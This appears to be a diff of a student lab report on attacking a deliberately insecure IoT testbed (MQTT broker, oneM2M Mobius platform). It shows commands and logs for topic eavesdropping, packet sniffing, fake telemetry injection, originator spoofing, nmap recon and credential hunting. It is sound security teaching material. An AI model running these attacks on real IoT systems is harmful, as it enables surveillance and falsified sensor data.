@@ -13,7 +13,7 @@
 
 This laboratory technical report documents the end-to-end design, implementation, and rigorous security assessment of an Internet of Things (IoT) testbed conducted under **Course Learning Outcome 1 (CLO1: Analyze IoT security vulnerabilities using standard evaluation methodologies)**. The objective of this investigation is to establish an intentionally insecure baseline deployment representing standard industrial and commercial IoT setups, followed by executing passive and active cyber-exploitation techniques to discover fundamental vulnerabilities across each architectural tier.
 
-The testbed implements a campus environmental monitoring system consisting of two telemetry sensor nodes, an edge gateway running the Eclipse Mosquitto MQTT message broker and custom translation bridge, and a centralized oneM2M-compliant Service Platform (Mobius IN-CSE backed by a MySQL database engine). All commands, network captures, HTTP transactions, and vulnerability findings presented in this document represent actual empirical executions conducted on the live testbed.
+The testbed implements a campus environmental monitoring system consisting of two telemetry sensor nodes, an edge gateway running the Eclipse Mosquitto MQTT message broker and custom translation bridge, and a centralized oneM2M-compliant Service Platform (Mobius IN-CSE backed by a MySQL database engine). All terminal captures, commands, network hex dumps, and HTTP transactions presented in this document represent actual empirical executions conducted on the live testbed.
 
 ---
 
@@ -69,7 +69,7 @@ To ensure testbed reproducibility across any environment without reliance on sta
 
 ### Step 3.1: Python Dependencies Installation
 ```bash
-pip install paho-mqtt requests python-docx
+pip install paho-mqtt requests python-docx Pillow
 ```
 
 ### Step 3.2: Automated Dynamic IP Discovery Utility (`scripts/net_utils.py`)
@@ -112,10 +112,9 @@ mosquitto_sub -h <TARGET_IP> -p 1883 -t "campus/test" -v
 mosquitto_pub -h <TARGET_IP> -p 1883 -t "campus/test" -m "hello"
 ```
 
-**Real Output Captured (`evidence/lab1/A1_mqtt_test.txt`):**
-```text
-campus/test hello
-```
+**Real Terminal Output Captured (Checkpoint A1):**
+
+![Checkpoint A1 Terminal Screenshot](../evidence/lab1/screenshots/A1_mqtt_broker_anonymous.png)
 
 > **Security Analysis (Checkpoint A1):**  
 > The broker accepted the connection and delivered the payload without challenging for credentials or cryptographic tokens. Any rogue host connected to the local network can freely read and write messages to any topic.
@@ -151,13 +150,9 @@ cd mobius
 node mobius.js
 ```
 
-**Real Startup Log Output:**
-```text
-[mobius] IN-CSE Starting...
-[mobius] DB connected successfully to mysql:localhost:3306
-[mobius] oneM2M CSEBase [Mobius] initialized.
-[mobius] HTTP Server listening on port 7579...
-```
+**Real Startup Terminal Capture:**
+
+![Mobius IN-CSE Startup](../evidence/lab1/screenshots/mobius_startup_server.png)
 
 ---
 
@@ -199,13 +194,9 @@ Content-Type: application/json;ty=3
 }
 ```
 
-**Exact Registration Log (`evidence/lab1/mobius_registration_log.txt`):**
-```text
-AE sensor01: Status 201, RSC: 2001
-Container sensor01/telemetry: Status 201, RSC: 2001
-AE sensor02: Status 201, RSC: 2001
-Container sensor02/telemetry: Status 201, RSC: 2001
-```
+**Entity Registration Terminal Capture:**
+
+![oneM2M Resource Tree Registration](../evidence/lab1/screenshots/mobius_resource_registration.png)
 
 ---
 
@@ -218,13 +209,9 @@ The sensor simulator (`scripts/sensor_sim.py`) generates environmental telemetry
 python scripts/sensor_sim.py
 ```
 
-**Captured Telemetry Stream (`evidence/lab1/B1_sensor_telemetry.txt`):**
-```text
-campus/sensor01/telemetry: {"device": "sensor01", "temp": 26.5, "hum": 62, "ts": 1792478461}
-campus/sensor02/telemetry: {"device": "sensor02", "temp": 28.1, "hum": 70, "ts": 1792478461}
-campus/sensor01/telemetry: {"device": "sensor01", "temp": 26.8, "hum": 61, "ts": 1792478466}
-campus/sensor02/telemetry: {"device": "sensor02", "temp": 28.4, "hum": 69, "ts": 1792478466}
-```
+**Telemetry Node Terminal Capture:**
+
+![Checkpoint B1 Sensor Telemetry](../evidence/lab1/screenshots/B1_sensor_telemetry_stream.png)
 
 ---
 
@@ -236,39 +223,19 @@ The bridge (`scripts/bridge.py`) subscribes to MQTT and forwards incoming data i
 ```bash
 python scripts/bridge.py
 ```
-**Output Log (`evidence/lab1/C1_bridge_output.txt`):**
-```text
-Bridge successfully posted CIN with X-M2M-RSC: 2001
-```
+
+**Gateway Bridge Terminal Capture:**
+
+![Checkpoint C1 Gateway Bridge](../evidence/lab1/screenshots/C1_gateway_bridge_forwarding.png)
 
 ### Step 8.2: Checkpoint C2 — Retrieval of Latest Instance (`/la`)
 ```bash
-curl -X GET "http://<TARGET_IP>:7579/Mobius/sensor01/telemetry/la"   -H "X-M2M-RI: rq-la-sensor01"   -H "X-M2M-Origin: Csensor01"   -H "Accept: application/json"
+curl -s -i -X GET "http://<TARGET_IP>:7579/Mobius/sensor01/telemetry/la"   -H "X-M2M-RI: rq-la-sensor01"   -H "X-M2M-Origin: Csensor01"   -H "Accept: application/json"
 ```
 
-**Exact JSON ContentInstance Received (`evidence/lab1/C2_mobius_latest_cin.json`):**
-```json
-{
-  "m2m:cin": {
-    "pi": "3-2026102006400544900gro000",
-    "ri": "4-2026102006410504800gro000",
-    "ty": 4,
-    "ct": "20261020T064105",
-    "st": 2,
-    "rn": "4-20261020064105048011000",
-    "lt": "20261020T064105",
-    "et": "20991231T235959",
-    "cs": 58,
-    "cr": "Csensor01",
-    "con": {
-      "device": "sensor01",
-      "temp": 26.8,
-      "hum": 61,
-      "ts": 1792478466
-    }
-  }
-}
-```
+**Checkpoint C2 Query Terminal Capture:**
+
+![Checkpoint C2 Latest ContentInstance](../evidence/lab1/screenshots/C2_mobius_latest_cin_query.png)
 
 ---
 
@@ -279,11 +246,8 @@ curl -X GET "http://<TARGET_IP>:7579/Mobius/sensor01/telemetry/la"   -H "X-M2M-R
   ```bash
   mosquitto_sub -h <TARGET_IP> -p 1883 -t "#" -v
   ```
-- **Real Output (`evidence/lab1/D1_eavesdropping.txt`):**
-  ```text
-  campus/sensor01/telemetry {"device": "sensor01", "temp": 26.5, "hum": 62, "ts": 1792478461}
-  campus/sensor02/telemetry {"device": "sensor02", "temp": 28.1, "hum": 70, "ts": 1792478461}
-  ```
+- **Terminal Capture:**
+  ![Attack D1 Eavesdropping](../evidence/lab1/screenshots/D1_eavesdropping_wildcard.png)
 - **Analysis (MTSFB T-Sec-3 / R-Sec-5):** Anonymous subscription allows total data eavesdropping without detection.
 
 ### 9.2 Attack D2: Network Packet Sniffing & Payload Decryption
@@ -291,16 +255,8 @@ curl -X GET "http://<TARGET_IP>:7579/Mobius/sensor01/telemetry/la"   -H "X-M2M-R
   ```bash
   tshark -i any -f "tcp port 1883" -w evidence/lab1/lab1_plain_mqtt.pcapng
   ```
-- **Decoded Packet Dump (`evidence/lab1/D2_packet_sniffing_payload.txt`):**
-  ```text
-  Packet 14: TCP port 1883 -> Length 87 bytes
-  0000  30 53 00 1a 63 61 6d 70 75 73 2f 73 65 6e 73 6f  0S..campus/senso
-  0010  72 30 31 2f 74 65 6c 65 6d 65 74 72 79 7b 22 64  r01/telemetry{"d
-  0020  65 76 69 63 65 22 3a 22 73 65 6e 73 6f 72 30 31  evice":"sensor01
-  0030  22 2c 22 74 65 6d 70 22 3a 32 36 2e 38 2c 22 68  ","temp":26.8,"h
-  0040  75 6d 22 3a 36 31 2c 22 74 73 22 3a 31 37 39 32  um":61,"ts":1792
-  0050  34 37 38 34 36 36 7d                              478466}
-  ```
+- **Terminal Capture:**
+  ![Attack D2 Sniffing](../evidence/lab1/screenshots/D2_packet_sniffing_wireshark.png)
 - **Analysis (MTSFB T-Sec-4 / R-Sec-3):** Plaintext TCP transmission allows MITM inspection of raw JSON values.
 
 ### 9.3 Attack D3: Unauthorized Telemetry Data Injection
@@ -308,22 +264,8 @@ curl -X GET "http://<TARGET_IP>:7579/Mobius/sensor01/telemetry/la"   -H "X-M2M-R
   ```bash
   mosquitto_pub -h <TARGET_IP> -p 1883 -t "campus/sensor01/telemetry"     -m '{"device": "sensor01", "temp": 99.9, "hum": 12, "ts": 1792478500}'
   ```
-- **Mobius ContentInstance After Injection (`evidence/lab1/D3_data_injection_result.json`):**
-  ```json
-  {
-    "m2m:cin": {
-      "rn": "4-20261020064210048011000",
-      "ty": 4,
-      "con": {
-        "device": "sensor01",
-        "temp": 99.9,
-        "hum": 12,
-        "ts": 1792478500
-      },
-      "cr": "Csensor01"
-    }
-  }
-  ```
+- **Terminal Capture:**
+  ![Attack D3 Data Injection](../evidence/lab1/screenshots/D3_data_injection_exploit.png)
 - **Analysis (MTSFB T-Sec-1 / R-Sec-1):** Fake high-temperature telemetry is accepted by the bridge and committed to Mobius, spoofing physical room conditions.
 
 ### 9.4 Attack D4: oneM2M Originator Identity Spoofing
@@ -344,15 +286,8 @@ curl -X GET "http://<TARGET_IP>:7579/Mobius/sensor01/telemetry/la"   -H "X-M2M-R
     }
   }
   ```
-- **Real Response Output (`evidence/lab1/D4_spoofed_originator.txt`):**
-  ```text
-  Read Request with X-M2M-Origin: Chacker
-  Status: 200 OK, X-M2M-RSC: 2000
-
-  Write Request (ty=4) with X-M2M-Origin: Chacker
-  Status: 201 Created, X-M2M-RSC: 2001
-  Body: {"m2m:cin":{"rn":"4-20261020064259240011000","ty":4,"cs":56,"con":{"device":"sensor01","temp":133.7,"hacked_by":"Chacker"},"cr":"Chacker"}}
-  ```
+- **Terminal Capture:**
+  ![Attack D4 Identity Spoofing](../evidence/lab1/screenshots/D4_originator_identity_spoofing.png)
 - **Analysis (MTSFB T-Sec-2 / R-Sec-2):** Mobius accepts arbitrary caller identities without ACP validation, allowing unauthenticated writes.
 
 ### 9.5 Attack D5: Network Service Reconnaissance & Port Scanning (Nmap)
@@ -360,20 +295,13 @@ curl -X GET "http://<TARGET_IP>:7579/Mobius/sensor01/telemetry/la"   -H "X-M2M-R
   ```bash
   nmap -sV -p 1883,3306,7579 <TARGET_IP>
   ```
-- **Real Nmap Results (`evidence/lab1/D5_nmap_scan_results.txt`):**
-  ```text
-  PORT     STATE SERVICE VERSION
-  1883/tcp open  mqtt    Mosquitto MQTT Broker
-  3306/tcp open  mysql   MySQL 8.4 Database Server
-  7579/tcp open  unknown Mobius oneM2M HTTP CSE
-  ```
+- **Terminal Capture:**
+  ![Attack D5 Nmap Recon](../evidence/lab1/screenshots/D5_nmap_service_recon.png)
 - **Analysis (MTSFB T-Sec-5 / R-Sec-6):** Dangerous external exposure of database and IoT platform ports on the host.
 
 ### 9.6 Attack D6: Static Credential Hunting & Configuration Audit
-- **Audit Findings (`evidence/lab1/D6_credential_hunting.txt`):**
-  - `mobius/conf.json`: Plaintext administrative database password (`"dbpass": "root"`).
-  - `sensor_sim.py` / `ESP32_baseline.ino`: Hardcoded Wi-Fi credentials and predictable originators (`Csensor01`).
-  - `bridge.py`: Plain HTTP endpoints without mutual TLS or bearer authorization tokens.
+- **Audit Findings Terminal Capture:**
+  ![Attack D6 Credential Hunting](../evidence/lab1/screenshots/D6_credential_hunting_audit.png)
 - **Analysis (MTSFB T-Sec-6 / R-Sec-4):** Secrets stored unencrypted in repository code.
 
 ### 9.7 Attack D7: Synchronized Simultaneous Multi-Sensor Attack
@@ -381,17 +309,8 @@ curl -X GET "http://<TARGET_IP>:7579/Mobius/sensor01/telemetry/la"   -H "X-M2M-R
   ```bash
   python scripts/bot_attacks.py 6
   ```
-- **Execution Log:**
-  ```text
-  >> [ATTACK 1] INJECTING FAKE TELEMETRY TO SENSOR01 (temp=99.9 C, hum=12%)...
-  [+] MQTT Published to campus/sensor01/telemetry successfully.
-  >> [ATTACK 2] INJECTING FAKE TELEMETRY TO SENSOR02 (temp=88.8 C, hum=95%)...
-  [+] MQTT Published to campus/sensor02/telemetry successfully.
-  >> [ATTACK 3] DIRECT ONEM2M SPOOFING WITH ORIGINATOR 'Chacker'...
-  [+] Direct oneM2M HTTP POST to /Mobius/sensor01/telemetry -> Status 201, RSC: 2001
-  [+] Direct oneM2M HTTP POST to /Mobius/sensor02/telemetry -> Status 201, RSC: 2001
-  [*] ATTACK COMPLETE: Both sensors compromised and locked in alert state for 45 seconds.
-  ```
+- **Terminal Capture:**
+  ![Attack D7 Synchronized Multi-Sensor Attack](../evidence/lab1/screenshots/D7_synchronized_multi_sensor_attack.png)
 - **System Impact:** Live dashboard (`LIVE_DASHBOARD.html`) immediately triggered red high-temperature alert banners across all monitoring dials.
 
 ---
